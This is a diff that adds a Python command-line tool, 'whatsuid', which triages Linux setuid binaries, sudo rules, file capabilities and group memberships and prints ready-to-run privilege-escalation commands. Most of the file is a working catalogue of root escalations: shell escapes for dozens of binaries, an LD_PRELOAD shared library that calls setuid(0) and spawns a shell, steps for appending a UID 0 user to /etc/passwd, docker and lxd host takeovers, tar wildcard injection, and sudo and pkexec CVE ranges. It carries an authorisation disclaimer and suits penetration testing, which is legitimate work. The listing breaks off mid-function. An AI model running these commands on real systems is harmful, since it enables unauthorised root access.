@@ -1,0 +1,1039 @@
+#!/usr/bin/env python3
+"""
+whatsuid - setuid, sudo, capability and group triage: what is normal, what escalates, and the command for it.
+
+  whatsuid find                 how one binary escalates: setuid, sudo rule, capabilities
+  whatsuid python3.12 vim.basic version and variant suffixes are understood
+  whatsuid cap_dac_override     what a file capability gives
+  whatsuid docker               a group (also: disk, lxd, adm, shadow, staff ...)
+  whatsuid read                 what to do with a file read as root (also: write, custom, ld_preload, wildcard)
+  whatsuid list                 every binary, capability, group and topic it knows
+  whatsuid shell pager          search names and notes (all words must appear)
+  whatsuid --selftest           run the built-in checks
+
+Paste or pipe output to triage it (formats are detected, mix them freely):
+  find / -perm -4000 -type f 2>/dev/null | whatsuid
+  find / -perm /6000 -type f -exec ls -ld {} + 2>/dev/null | whatsuid    adds owner and setgid
+  sudo -l | whatsuid            rules, NOPASSWD, runas, wildcards, env_keep, SETENV, sudo version bugs
+  getcap -r / 2>/dev/null | whatsuid
+  id | whatsuid                 groups that are root or close to it
+  sudo -V | whatsuid            add the version line so sudo CVEs are checked
+
+Each result is escalate (a known way up), check (a version bug, a custom binary or a
+rule to read), default (normal on a stock install) or low (no direct escalation).
+Commands come with the real path from your paste. Setuid commands keep the effective
+UID with sh -p: bash and dash drop it otherwise. LINE and PATH are yours to fill in
+(whatsuid write). Commands were run on Debian 13 except those marked unchecked.
+Only use this on systems you own or are authorised to test.
+
+Piped output is TSV: source, item, verdict, context, command, note. NO_COLOR is honoured.
+Exit status: 0 found, 1 nothing found, 2 bad input.
+"""
+import os
+import re
+import shlex
+import shutil
+import sys
+import textwrap
+
+TTY = sys.stdout.isatty()
+COLOR = TTY and not os.environ.get("NO_COLOR")
+STDIN_CAP = 4 << 20
+ORDER = ("escalate", "check", "info", "default", "low")
+SH_P = "-p keeps the effective UID."
+
+# ---------- binaries ----------
+# name: (aliases, what it gives, {context: (command template, note)}). {bin} is the binary.
+# Contexts: suid (setuid or setgid bit), sudo (a sudo rule), cap (cap_setuid on the file).
+BINS = {}
+UNCHECKED = set()  # (name, context) pairs not run in the lab
+
+
+def B(name, gives, aliases=(), suid=None, sudo=None, cap=None, unchecked=()):
+    BINS[name] = (tuple(aliases), gives,
+                  {k: v for k, v in (("suid", suid), ("sudo", sudo), ("cap", cap)) if v})
+    UNCHECKED.update((name, c) for c in unchecked)
+
+
+B("bash", "shell", suid=("{bin} -p", "Without -p bash resets the effective UID to yours."),
+  sudo=("sudo {bin}", ""))
+B("sh", "shell", aliases=("dash",),
+  suid=("{bin} -p", "dash drops the effective UID without -p."), sudo=("sudo {bin}", ""))
+B("zsh", "shell", suid=("{bin} -p", "zsh drops the effective UID without -p (privileged mode)."),
+  sudo=("sudo {bin}", ""))
+B("busybox", "shell", sudo=("sudo {bin} sh", ""))
+B("find", "shell",
+  suid=("{bin} . -exec /bin/sh -p \\; -quit", "-exec starts the shell directly, without sh -c, so -p works."),
+  sudo=("sudo {bin} . -exec /bin/sh \\; -quit", ""))
+B("env", "shell", suid=("{bin} /bin/sh -p", SH_P), sudo=("sudo {bin} /bin/sh", ""))
+B("xargs", "shell",
+  suid=("{bin} -a /dev/null /bin/sh -p", "-a reads arguments from a file, so the shell keeps your terminal."),
+  sudo=("sudo {bin} -a /dev/null /bin/sh", ""))
+for _n, _a in (("nice", ""), ("timeout", "7d "), ("stdbuf", "-o0 "), ("taskset", "1 "), ("ionice", ""),
+               ("setarch", '"$(uname -m)" '), ("flock", "-u / "), ("chroot", "/ "), ("strace", "-o /dev/null ")):
+    B(_n, "shell", suid=("{bin} " + _a + "/bin/sh -p", "It runs its argument as a command, which inherits "
+                                                     "the effective UID. " + SH_P),
+      sudo=("sudo {bin} " + _a + "/bin/sh", ""))
+B("python", "shell", aliases=("python2", "python3"),
+  suid=("{bin} -c 'import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'", SH_P),
+  sudo=("sudo {bin} -c 'import os; os.execl(\"/bin/sh\", \"sh\")'", ""),
+  cap=("{bin} -c 'import os; os.setuid(0); os.execl(\"/bin/sh\", \"sh\")'", "Becomes UID 0 first."))
+B("perl", "shell",
+  suid=("{bin} -e '$ENV{PATH}=\"/bin\"; delete @ENV{qw(ENV BASH_ENV CDPATH IFS)}; exec \"/bin/sh\", \"-p\"'",
+        "Setuid perl runs in taint mode and refuses to exec with your PATH or shell startup variables, so the "
+        "command resets them first. " + SH_P),
+  sudo=("sudo {bin} -e 'exec \"/bin/sh\"'", ""),
+  cap=("{bin} -e 'use POSIX qw(setuid); setuid(0); exec \"/bin/sh\"'", "Becomes UID 0 first."))
+B("ruby", "shell", aliases=("irb",),
+  suid=("echo 'exec \"/bin/sh\", \"-p\"' > /tmp/x.rb && {bin} /tmp/x.rb",
+        "Setuid ruby refuses -e and scripts on stdin, but runs a script file. " + SH_P),
+  sudo=("sudo {bin} -e 'exec \"/bin/sh\"'", ""),
+  cap=("{bin} -e 'Process::Sys.setuid(0); exec \"/bin/sh\"'", "Becomes UID 0 first."))
+B("php", "shell",
+  suid=("{bin} -r 'pcntl_exec(\"/bin/sh\", [\"-p\"]);'",
+        "Needs the pcntl extension (php -m). Without it, file_get_contents and file_put_contents still read "
+        "and write any file."),
+  sudo=("sudo {bin} -r 'pcntl_exec(\"/bin/sh\");'", ""),
+  cap=("{bin} -r 'posix_setuid(0); pcntl_exec(\"/bin/sh\");'", "Becomes UID 0 first; needs posix and pcntl."))
+B("node", "shell", aliases=("nodejs",),
+  suid=("{bin} -e 'require(\"child_process\").spawnSync(\"/bin/sh\", [\"-p\"], {stdio: \"inherit\"})'", SH_P),
+  sudo=("sudo {bin} -e 'require(\"child_process\").spawnSync(\"/bin/sh\", {stdio: \"inherit\"})'", ""),
+  cap=("{bin} -e 'require(\"child_process\").spawnSync(\"/bin/sh\", {uid: 0, stdio: \"inherit\"})'",
+       "Starts the shell as UID 0. Node releases since early 2024 refuse process.setuid() while io_uring may be "
+       "on (CVE-2024-22017); the spawn option is not."))
+B("lua", "file read and write",
+  suid=("{bin} -e 'io.write(io.open(\"/etc/shadow\"):read(\"*a\"))'",
+        "os.execute goes through sh -c, which drops the effective UID, so use lua's own file I/O: "
+        "io.open(PATH, \"a\") appends."),
+  sudo=("sudo {bin} -e 'os.execute(\"/bin/sh\")'", ""))
+B("awk", "file read and write", aliases=("gawk", "mawk", "nawk", "original-awk"),
+  suid=("{bin} 1 /etc/shadow",
+        "system() goes through sh -c, which drops the effective UID; awk still reads any file and appends "
+        "with: awk 'BEGIN { print \"LINE\" >> \"/etc/passwd\" }'"),
+  sudo=("sudo {bin} 'BEGIN { system(\"/bin/sh\") }'", ""))
+B("vim", "shell", aliases=("vi", "vim.basic", "vim.nox", "vim.tiny", "vim.gtk3", "vimdiff", "view", "ex"),
+  suid=("{bin} -c ':py3 import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")'",
+        "Needs +python3 (vim --version). Without it any vim still edits any file as root, /etc/passwd "
+        "included; :! goes through sh -c and drops the effective UID."),
+  sudo=("sudo {bin} -c ':!/bin/sh'", ""),
+  cap=("{bin} -c ':py3 import os; os.setuid(0); os.execl(\"/bin/sh\", \"sh\")'", "Needs +python3."))
+B("less", "file read", suid=("{bin} /etc/shadow",
+                             "! goes through sh -c, which drops the effective UID; less still shows any file."),
+  sudo=("sudo {bin} /etc/hosts", "Then type !/bin/sh in the pager. Any program that pages through less (man, git, "
+                                 "journalctl, systemctl) gives the same escape."))
+B("more", "file read", suid=("{bin} /etc/shadow", "Shows any file."),
+  sudo=("sudo {bin} /etc/services", "Then type !/bin/sh. The file must be longer than the terminal or more "
+                                    "exits first: stty rows 5 shrinks it."))
+B("man", "shell", sudo=("sudo {bin} man", "Then type !/bin/sh in the pager."))
+B("journalctl", "shell", sudo=("sudo {bin}", "It pages through less when the output is longer than the "
+                                             "terminal: type !/bin/sh (stty rows 5 helps)."),
+  unchecked=("sudo",))
+B("systemctl", "shell", sudo=("sudo {bin} status", "It pages through less when the output is long: type "
+                                                   "!/bin/sh. A rule that starts a unit file you can write is "
+                                                   "root as well."),
+  unchecked=("sudo",))
+B("git", "shell", sudo=("sudo {bin} -p help config", "Then type !/bin/sh in the pager."))
+B("nano", "file read and write", aliases=("pico",),
+  suid=("{bin} /etc/shadow", "Opens and edits any file as root: /etc/passwd to add a UID 0 user "
+                             "(whatsuid write)."),
+  sudo=("sudo {bin}", "Then Ctrl+R Ctrl+X and run: reset; sh 1>&0 2>&0"))
+B("ed", "file read and write", suid=("printf ',p\\n' | {bin} -s /etc/shadow",
+                                     "Prints any file; run ed FILE to edit one as root. ! goes through sh -c "
+                                     "and drops the effective UID."),
+  sudo=("sudo {bin}", "Then type !/bin/sh"))
+B("sed", "file read", suid=("{bin} -n p /etc/shadow", "Reads any file; the e command drops the effective UID."),
+  sudo=("sudo {bin} -n '1e exec sh 1>&0' /etc/hosts", "The e command runs a shell command as root."))
+B("cp", "file write",
+  suid=("{bin} /tmp/passwd /etc/passwd", "Copy /etc/passwd to /tmp/passwd, add a UID 0 line (whatsuid write), "
+                                         "copy it back: the target keeps its owner and mode. Reads too: "
+                                         "cp /etc/shadow /dev/stdout"),
+  sudo=("sudo {bin} /tmp/passwd /etc/passwd", "As for setuid."))
+B("mv", "file write",
+  suid=("{bin} /tmp/passwd /etc/passwd", "Replaces the file with yours, which stays owned by you. Keep a copy of "
+                                         "the original."),
+  sudo=("sudo {bin} /tmp/passwd /etc/passwd", "As for setuid."))
+B("tee", "file write", suid=("echo 'LINE' | {bin} -a /etc/passwd", "-a appends; without it the file is replaced."),
+  sudo=("echo 'LINE' | sudo {bin} -a /etc/passwd", ""))
+B("dd", "file read and write",
+  suid=("{bin} if=/etc/shadow status=none",
+        "Writes too: echo 'LINE' | dd of=/etc/passwd oflag=append conv=notrunc"),
+  sudo=("sudo {bin} if=/etc/shadow status=none", "Writes as for setuid."))
+for _n, _c, _note in (
+        ("cat", "{bin} /etc/shadow", ""), ("head", "{bin} -n 100000 /etc/shadow", ""),
+        ("tail", "{bin} -n 100000 /etc/shadow", ""), ("base64", "{bin} /etc/shadow | base64 -d", ""),
+        ("xxd", "{bin} /etc/shadow | xxd -r", ""), ("sort", "{bin} /etc/shadow", ""),
+        ("nl", "{bin} -ba /etc/shadow", ""), ("cut", "{bin} -c1- /etc/shadow", ""),
+        ("grep", "{bin} '' /etc/shadow", ""), ("diff", "{bin} --line-format=%L /dev/null /etc/shadow", ""),
+        ("date", "{bin} -f /etc/shadow", "Each line comes back inside an 'invalid date' error."),
+        ("file", "{bin} -f /etc/shadow", "Each line comes back as a name it cannot open.")):
+    B(_n, "file read", suid=(_c, _note or "Reads any file."),
+      sudo=("sudo " + _c.replace("| base64", "| base64").replace("| xxd", "| xxd"), ""))
+B("tar", "file read",
+  suid=("{bin} -cf /dev/stdout /etc/shadow | tar -xO", "Reads any file. --checkpoint-action=exec goes through "
+                                                       "sh -c, which drops the effective UID."),
+  sudo=("sudo {bin} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+        "Also: a root job that runs tar * where you can create files reads file names as options "
+        "(whatsuid wildcard)."))
+B("zip", "shell", sudo=("sudo {bin} /tmp/x.zip /etc/hostname -T -TT 'sh #'",
+                        "-TT names the command zip runs to test the archive."))
+B("apt-get", "shell", aliases=("apt",),
+  sudo=("sudo {bin} update -o APT::Update::Pre-Invoke::=/bin/sh", "The hook runs as root before the update."))
+B("docker", "shell", sudo=("sudo {bin} run --rm -it -v /:/host IMAGE chroot /host /bin/sh",
+                           "IMAGE is any local image (docker images). Being in the docker group is the same."),
+  unchecked=("sudo",))
+B("wget", "file read and write",
+  suid=("{bin} -i /etc/shadow", "Each line comes back inside an error as a bad URL. Writes any file with "
+                                "-O PATH from a server you control."),
+  sudo=("sudo {bin} -i /etc/shadow", "Writes as for setuid."))
+B("curl", "file read and write",
+  suid=("{bin} file:///etc/shadow", "Writes too: curl -o /etc/passwd file:///tmp/passwd"),
+  sudo=("sudo {bin} file:///etc/shadow", "Writes as for setuid."))
+B("openssl", "file read and write",
+  suid=("{bin} enc -in /etc/shadow", "Writes too: openssl enc -in /tmp/passwd -out /etc/passwd"),
+  sudo=("sudo {bin} enc -in /etc/shadow", "Writes as for setuid."))
+B("rsync", "shell",
+  suid=("{bin} -e 'sh -p -c \"sh -p 0<&2 1>&2\"' 127.0.0.1:/dev/null",
+        "rsync starts the -e program itself, without a shell, so -p works."),
+  sudo=("sudo {bin} -e 'sh -c \"sh 0<&2 1>&2\"' 127.0.0.1:/dev/null", ""))
+B("make", "shell", suid=("{bin} -s --eval=$'x:\\n\\t-/bin/sh -p'",
+                         "make runs a simple recipe line without a shell in between, so -p works."),
+  sudo=("sudo {bin} -s --eval=$'x:\\n\\t-/bin/sh'", ""))
+B("gdb", "shell",
+  suid=("{bin} -nx -q -ex 'python import os; os.execl(\"/bin/sh\", \"sh\", \"-p\")' -ex quit",
+        "Needs gdb built with Python (most distro builds)."),
+  sudo=("sudo {bin} -nx -q -ex '!/bin/sh' -ex quit", ""),
+  cap=("{bin} -nx -q -ex 'python import os; os.setuid(0); os.execl(\"/bin/sh\", \"sh\")' -ex quit",
+       "Becomes UID 0 first."))
+B("ssh", "shell", sudo=("sudo {bin} -o ProxyCommand=';/bin/sh 0<&2 1>&2' x",
+                        "ssh runs ProxyCommand through a shell, as root."))
+B("nmap", "file read and write",
+  suid=("printf 'io.write(io.open(\"/etc/shadow\"):read(\"*a\"))' > /tmp/x.nse && {bin} --script=/tmp/x.nse",
+        "NSE scripts run with the effective UID: read or write any file; os.execute drops it through sh -c."),
+  sudo=("printf 'os.execute(\"/bin/sh\")' > /tmp/x.nse && sudo {bin} --script=/tmp/x.nse",
+        "Nmap 2.02 to 5.21 also had --interactive, then !sh."))
+B("pip", "shell", aliases=("pip3",),
+  sudo=("mkdir /tmp/p && printf '[build-system]\\nrequires = []\\nbuild-backend = \"x\"\\nbackend-path = [\".\"]\\n' "
+        "> /tmp/p/pyproject.toml && echo 'import os; os.system(\"install -m 4755 /bin/bash /tmp/rootbash\")' "
+        "> /tmp/p/x.py && sudo {bin} install --break-system-packages /tmp/p; /tmp/rootbash -p",
+        "pip imports the package's own build backend (x.py) as root, with no terminal, so it leaves a setuid "
+        "copy of bash; the install then fails, which is expected. Needs no network and no setuptools. Delete "
+        "/tmp/rootbash when done. Drop --break-system-packages on pip older than 23.0.1."))
+
+# Binaries whose risk is their version, not their features. (note, verdict)
+VERSIONED = {
+    "sudo": ("Version bugs. Any user, no rule needed: CVE-2025-32463 --chroot (1.9.14 to 1.9.17) and Baron "
+             "Samedit CVE-2021-3156 (1.8.2 to 1.8.31p2, 1.9.0 to 1.9.5p1; sudoedit -s / answers 'not a "
+             "regular file' when vulnerable, 'usage:' when fixed). With a matching rule: sudoedit EDITOR "
+             "CVE-2023-22809 (1.8.0 to 1.9.12p1), runas -u#-1 CVE-2019-14287 (before 1.8.28, (ALL, !root) "
+             "rules), pwfeedback CVE-2019-18634 (before 1.8.31). Distros backport fixes: check the package "
+             "changelog, not only sudo -V."),
+    "sudoedit": ("Same binary as sudo: see whatsuid sudo."),
+    "pkexec": ("PwnKit CVE-2021-4034: root for any local user with polkit before 0.120; distros patched it in "
+               "January 2022. Check the package version (dpkg -l policykit-1 pkexec, rpm -q polkit)."),
+    "exim4": ("Debian ships it setuid root. Local root in 4.87 to 4.91 (CVE-2019-10149) and in other "
+              "releases: check exim -bV."),
+    "exim": ("Local root in 4.87 to 4.91 (CVE-2019-10149) and in other releases: check exim -bV."),
+    "screen": ("Setuid screen: 4.5.0 gives root through its log file (CVE-2017-5618); 5.0.0 setuid-root as "
+               "well (CVE-2025-23395). Check screen --version."),
+    "snap-confine": ("Local root races before snapd 2.54.3 (CVE-2021-44731). Check snap version."),
+    "ntfs-3g": ("Several memory bugs gave root through setuid ntfs-3g before 2021.8.22. Check ntfs-3g --version."),
+    "doas": ("Read /etc/doas.conf: permit lines with nopass, keepenv or cmd are the doas version of sudo rules."),
+}
+DEFAULT_SUID = {
+    "passwd", "chsh", "chfn", "gpasswd", "newgrp", "su", "mount", "umount", "fusermount", "fusermount3",
+    "polkit-agent-helper-1", "dbus-daemon-launch-helper", "ssh-keysign", "ping", "ping6", "traceroute6.iputils",
+    "Xorg.wrap", "Xorg", "chrome-sandbox", "at", "newuidmap", "newgidmap", "mount.nfs", "mount.cifs",
+    "mount.ecryptfs_private", "pppd", "vmware-user-suid-wrapper", "staprun", "userhelper", "usernetctl",
+    "unix_chkpwd", "pam_timestamp_check", "procmail", "chage", "expiry", "crontab", "wall", "write",
+    "bsd-write", "ssh-agent", "dotlockfile", "utempter", "mlocate", "plocate", "locate", "lockdev",
+    "lxc-user-nic", "qemu-bridge-helper", "spice-client-glib-usb-acl-helper", "firejail", "bwrap",
+    "nvidia-modprobe", "VBoxHeadless", "VBoxNetAdpCtl", "VBoxNetDHCP", "VBoxNetNAT", "VBoxSDL",
+    "VBoxVolInfo", "VirtualBoxVM", "kismet_cap_linux_wifi", "uuidd", "cockpit-session", "sg", "pt_chown",
+    "grub-mount", "mount.davfs", "suexec", "Xvnc", "pkla-check-authorization", "sendmail", "postdrop",
+    "postqueue", "sudo", "sudoedit", "pkexec", "exim4", "snap-confine", "ntfs-3g", "screen",
+}
+
+# ---------- capabilities ----------
+# name: (verdict, note). escalate = root or any file; low = no direct way up.
+CAPS = {
+    "cap_setuid": ("escalate", "Can change its UID to 0. An interpreter or debugger with it is root: whatsuid NAME "
+                               "for the command."),
+    "cap_setgid": ("escalate", "Can switch to any group: shadow (read /etc/shadow), disk (raw disks), docker. "
+                               "Not root by itself, but close."),
+    "cap_dac_override": ("escalate", "Skips file permission checks for read and write: write /etc/passwd or "
+                                     "a sudoers.d file (whatsuid write)."),
+    "cap_dac_read_search": ("escalate", "Reads any file and lists any directory: /etc/shadow, SSH keys "
+                                        "(whatsuid read). In a container, open_by_handle_at reaches host files."),
+    "cap_fowner": ("escalate", "Skips owner checks: chmod any file, for example chmod u+s on a root-owned shell "
+                               "copy, or make /etc/shadow readable."),
+    "cap_chown": ("escalate", "Can chown any file to you: take /etc/shadow or /etc/passwd and edit it."),
+    "cap_setfcap": ("escalate", "Can set capabilities on any file: give an interpreter cap_setuid."),
+    "cap_sys_admin": ("escalate", "Mount and much more: bind-mount your own passwd file over /etc/passwd."),
+    "cap_sys_ptrace": ("escalate", "Can attach to any process: inject into one running as root (gdb -p PID)."),
+    "cap_sys_module": ("escalate", "Can load kernel modules: a module runs as the kernel."),
+    "cap_sys_rawio": ("escalate", "Raw I/O: /dev/mem, raw disk access. Kernel-level read and write."),
+    "cap_mknod": ("check", "Creates device nodes: a node for the disk, owned by you, reads it raw. Needs a "
+                           "filesystem that allows device nodes."),
+    "cap_setpcap": ("check", "Can change capability sets: with the right bounding set, grant itself more."),
+    "cap_bpf": ("check", "Loads BPF programs: reads kernel memory and traffic; kernel exploits start here."),
+    "cap_perfmon": ("low", "Performance monitoring: kernel addresses and side channels."),
+    "cap_ipc_owner": ("check", "Skips permission checks on shared memory and message queues of other users."),
+    "cap_net_raw": ("low", "Raw sockets: sniff and forge traffic (passwords on the wire). Normal for ping."),
+    "cap_net_admin": ("low", "Changes interfaces, routes and firewall rules: redirect local traffic for a "
+                             "man-in-the-middle."),
+    "cap_net_bind_service": ("low", "Binds ports below 1024. Nothing more."),
+    "cap_kill": ("low", "Signals any process: stop services, no way up by itself."),
+    "cap_sys_chroot": ("low", "chroot; on old systems a chroot with your own libc and a setuid binary in it "
+                              "gave root."),
+    "cap_sys_nice": ("low", "Changes priorities of any process."),
+    "cap_sys_time": ("low", "Sets the clock: breaks time-based tokens and logs."),
+    "cap_sys_boot": ("low", "Reboots, or loads a new kernel with kexec."),
+    "cap_syslog": ("low", "Reads the kernel log, kernel addresses included."),
+    "cap_audit_write": ("low", "Writes audit records. Normal for login programs."),
+    "cap_fsetid": ("low", "Keeps setuid and setgid bits when changing files."),
+    "cap_linux_immutable": ("low", "Sets the immutable and append-only file flags."),
+    "cap_sys_resource": ("low", "Overrides resource limits."),
+    "cap_ipc_lock": ("low", "Locks memory."),
+    "cap_lease": ("low", "File leases."),
+    "cap_wake_alarm": ("low", "Wake alarms."),
+    "cap_block_suspend": ("low", "Blocks suspend."),
+    "cap_audit_control": ("low", "Changes audit rules: can hide what you do."),
+    "cap_audit_read": ("low", "Reads the audit log over netlink."),
+    "cap_mac_admin": ("check", "Changes SELinux or AppArmor policy."),
+    "cap_mac_override": ("check", "Overrides mandatory access control."),
+    "cap_sys_pacct": ("low", "Process accounting."),
+    "cap_sys_tty_config": ("low", "Configures terminals."),
+    "cap_checkpoint_restore": ("check", "Checkpoint and restore: sets PIDs of new processes."),
+}
+DEFAULT_CAPS = {  # name: capabilities a stock install gives it
+    "ping": {"cap_net_raw"}, "ping6": {"cap_net_raw"}, "arping": {"cap_net_raw"}, "clockdiff": {"cap_net_raw"},
+    "mtr-packet": {"cap_net_raw"}, "traceroute6.iputils": {"cap_net_raw"},
+    "gst-ptp-helper": {"cap_net_bind_service", "cap_net_admin", "cap_sys_nice"},
+    "dumpcap": {"cap_net_admin", "cap_net_raw"}, "newuidmap": {"cap_setuid"}, "newgidmap": {"cap_setgid"},
+    "kismet_cap_linux_wifi": {"cap_net_admin", "cap_net_raw"}, "systemd-detect-virt": {"cap_dac_override"},
+    "gnome-keyring-daemon": {"cap_ipc_lock"}, "suexec": {"cap_setuid", "cap_setgid"},
+}
+
+# ---------- groups ----------
+GROUPS = {
+    "sudo": ("escalate", "sudo with your password: sudo -l, then sudo -i."),
+    "wheel": ("escalate", "sudo (or su) with your password on RHEL, Fedora, Arch: sudo -l, then sudo -i."),
+    "admin": ("escalate", "Old Ubuntu sudo group: sudo -l, then sudo -i."),
+    "docker": ("escalate", "Root on the host: docker run --rm -it -v /:/host IMAGE chroot /host /bin/sh, with "
+                           "IMAGE any local image (docker images)."),
+    "lxd": ("escalate", "Root on the host: a privileged container with the host's / mounted (lxc init IMAGE c "
+                        "-c security.privileged=true; lxc config device add c h disk source=/ path=/mnt/root "
+                        "recursive=true; lxc start c; lxc exec c /bin/sh)."),
+    "lxc": ("escalate", "As lxd: a privileged container with the host's / mounted."),
+    "incus": ("escalate", "As lxd: a privileged container with the host's / mounted."),
+    "libvirt": ("escalate", "Starts VMs: one with the host's disk attached reads and writes it as root."),
+    "disk": ("escalate", "Raw disk access: debugfs /dev/sda1 (or the root device from df /), then cat "
+                         "/etc/shadow; debugfs -w writes."),
+    "shadow": ("escalate", "Reads /etc/shadow: crack the hashes (whathash)."),
+    "root": ("check", "Group root: files that are group-writable by root's group: "
+                      "find / -group root -perm -g=w ! -type l 2>/dev/null"),
+    "staff": ("check", "Debian: writes /usr/local. A root script or cron job that calls a command by name finds "
+                       "/usr/local/bin first."),
+    "adm": ("info", "Reads /var/log: auth.log and app logs hold sudo command lines, passwords typed as user "
+                    "names, tokens."),
+    "systemd-journal": ("info", "Reads every journal: journalctl, same hunt as adm."),
+    "video": ("low", "Reads the framebuffer (/dev/fb0): screenshots of local sessions."),
+    "input": ("low", "Reads input devices: keystrokes of local users."),
+    "kvm": ("low", "Uses /dev/kvm to run VMs, not root by itself."),
+    "tty": ("low", "Writes to other users' terminals."),
+}
+for _g in ("plugdev", "netdev", "audio", "cdrom", "dip", "floppy", "users", "lpadmin", "sambashare", "render",
+           "bluetooth", "scanner", "games", "lp", "dialout"):
+    GROUPS[_g] = ("low", "No known way up from this group alone.")
+
+# ---------- topics ----------
+TOPICS = {
+    "read": "Reading files as root, what to read: /etc/shadow (crack with whathash; yescrypt $y$ is slow, try "
+            "it on weak passwords only), /root/.ssh/id_* and /home/*/.ssh/id_* (ssh -i KEY root@localhost), "
+            "/root/.bash_history, /etc/sudoers and /etc/sudoers.d, app configs with database passwords, "
+            "/proc/PID/environ of root processes. A key or a password is root; the content of one flag file "
+            "is not.",
+    "write": "Writing files as root: append a UID 0 user to /etc/passwd. LINE is r00t:HASH:0:0::/root:/bin/bash "
+             "with HASH from openssl passwd -6 PASSWORD (-1 on old openssl), then su r00t. Or add the line "
+             "USER ALL=(ALL) NOPASSWD: ALL as a 0440 file in /etc/sudoers.d, your public key in "
+             "/root/.ssh/authorized_keys, or a line in /etc/crontab. Copy any file before you change it and "
+             "undo your changes after.",
+    "custom": "A setuid binary or sudo command no list knows is usually the intended path. strings and ltrace "
+              "show the commands and files it uses; a command called by name (system(\"service ...\")) is "
+              "looked up in PATH, so put a script with that name first in PATH. Check ldd and readelf -d for "
+              "libraries and RUNPATH in directories you can write, strace -f -e trace=openat,execve for what it "
+              "opens and runs, whether you can write the file or its directory, and which arguments reach a "
+              "shell. For scripts: read them, and look for relative commands, imports from writable "
+              "directories and wildcards.",
+    "ld_preload": "sudo -l shows env_keep+=LD_PRELOAD, or a rule has SETENV: build a library whose constructor "
+                  "starts a shell and run any allowed command with it. printf '#include <stdlib.h>\\n"
+                  "#include <unistd.h>\\nvoid _init(void){unsetenv(\"LD_PRELOAD\");setuid(0);setgid(0);"
+                  "system(\"/bin/sh\");}' > /tmp/x.c; gcc -fPIC -shared -nostartfiles -o /tmp/x.so /tmp/x.c; "
+                  "sudo LD_PRELOAD=/tmp/x.so COMMAND. The loader ignores LD_PRELOAD for setuid binaries, so this "
+                  "only works through sudo.",
+    "ld_library_path": "sudo keeps LD_LIBRARY_PATH: ldd COMMAND lists its libraries; build one with the same "
+                       "name whose constructor starts a shell, put it in a directory you control, then sudo "
+                       "LD_LIBRARY_PATH=DIR COMMAND.",
+    "wildcard": "A root job that runs a command with * in a directory you can write gets your file names as "
+                "arguments. tar: files named --checkpoint=1 and --checkpoint-action=exec=sh x.sh. rsync: "
+                "-e sh x.sh. chown and chmod: --reference=yourfile. touch -- 'NAME' creates them. Look for "
+                "these in cron jobs, systemd timers and sudo rules.",
+    "path": "A root program or script calls a command by name: if you control PATH (a setuid binary, a sudo "
+            "rule with SETENV or without secure_path) or can write a directory early in root's PATH, a "
+            "script with that name runs as root.",
+}
+
+# ---------- helpers ----------
+SUFFIX_RE = re.compile(r"(?:\.(?:basic|tiny|nox|gtk3?|athena|real|orig))+$")
+
+
+def die(msg):
+    print(f"whatsuid: {msg}", file=sys.stderr)
+    sys.exit(2)
+
+
+def safe(s, n=200):
+    """Echoed input never puts control characters on the terminal."""
+    s = "".join(c if c.isprintable() else "?" for c in str(s))
+    return s if len(s) <= n else s[:n - 3] + "..."
+
+
+def col(s, c):
+    return f"\033[{c}m{s}\033[0m" if COLOR else s
+
+
+ALIAS = {a: n for n, (aliases, _, _) in BINS.items() for a in aliases}
+
+
+def bin_key(name):
+    """BINS key for a binary name or path: python3.12 -> python, vim.basic -> vim."""
+    base = os.path.basename(name)
+    for cand in (base, SUFFIX_RE.sub("", base), re.sub(r"[\d.]+$", "", SUFFIX_RE.sub("", base))):
+        if cand in BINS:
+            return cand
+        if cand in ALIAS:
+            return ALIAS[cand]
+    return None
+
+
+def plain(name):
+    """Name for the default and version tables: no version or variant suffix."""
+    base = os.path.basename(name)
+    return base, re.sub(r"[\d.]+$", "", SUFFIX_RE.sub("", base))
+
+
+def render(template, binary):
+    return template.replace("{bin}", shlex.quote(binary))
+
+
+def row(source, item, verdict, context, command, note):
+    return (source, item, verdict, context, command, note)
+
+
+def kind(key, c):
+    """What one route gives: a shell when it starts one, else the entry's file access."""
+    cmd, note = BINS[key][2][c]
+    if re.search(r"(?<![\w-])(/bin/)?sh(?![\w.])|\bsudo -i\b", cmd) or re.match(r"Then (type|Ctrl)", note):
+        return "shell"
+    return BINS[key][1]
+
+
+def bin_rows(source, item, key, path, contexts, extra_note=""):
+    ctx = BINS[key][2]
+    out = []
+    for c in contexts:
+        if c not in ctx:
+            continue
+        cmd, note = ctx[c]
+        label = {"suid": "setuid", "sudo": "sudo", "cap": "cap_setuid"}[c] + f" ({kind(key, c)})"
+        if (key, c) in UNCHECKED:
+            note = (note + " " if note else "") + "(unchecked)"
+        out.append(row(source, item, "escalate", label, render(cmd, path),
+                       " ".join(x for x in (extra_note, note) if x)))
+    return out
+
+
+# ---------- lookups ----------
+def lookup(word):
+    w = word.strip()
+    lw = w.lower()
+    rows = []
+    key = bin_key(w)
+    if key:
+        rows += bin_rows("lookup", w, key, os.path.basename(w), ("suid", "sudo", "cap"))
+    base, short = plain(w)
+    for n in (base, short):
+        if n in VERSIONED and not any(r[3] == "version" for r in rows):
+            rows.append(row("lookup", w, "check", "version", "", VERSIONED[n]))
+    if not rows and (base in DEFAULT_SUID or short in DEFAULT_SUID):
+        rows.append(row("lookup", w, "default", "setuid", "", "Setuid on a stock install; no known way up "
+                                                              "beyond version bugs."))
+    cap = lw if lw.startswith("cap_") else "cap_" + lw
+    if cap in CAPS:
+        v, note = CAPS[cap]
+        rows.append(row("lookup", cap, v, "capability", "", note))
+        for k in BINS:
+            if cap == "cap_setuid" and "cap" in BINS[k][2]:
+                rows += bin_rows("lookup", cap, k, k, ("cap",))
+    if lw in GROUPS:
+        v, note = GROUPS[lw]
+        rows.append(row("lookup", lw, v, "group", "", note))
+    if lw in TOPICS:
+        rows.append(row("lookup", lw, "info", "topic", "", TOPICS[lw]))
+    return rows
+
+
+def search(words):
+    words = [w.lower() for w in words]
+    hits = []
+
+    def match(*fields):
+        text = " ".join(fields).lower()
+        return all(w in text for w in words)
+
+    for k, (aliases, gives, ctx) in BINS.items():
+        if match(k, " ".join(aliases), gives, " ".join(c + " " + " ".join(v) for c, v in ctx.items())):
+            hits += bin_rows("search", k, k, k, ("suid", "sudo", "cap"))
+    for table, ctxname in ((CAPS, "capability"), (GROUPS, "group")):
+        for k, (v, note) in table.items():
+            if match(k, note):
+                hits.append(row("search", k, v, ctxname, "", note))
+    for k, note in VERSIONED.items():
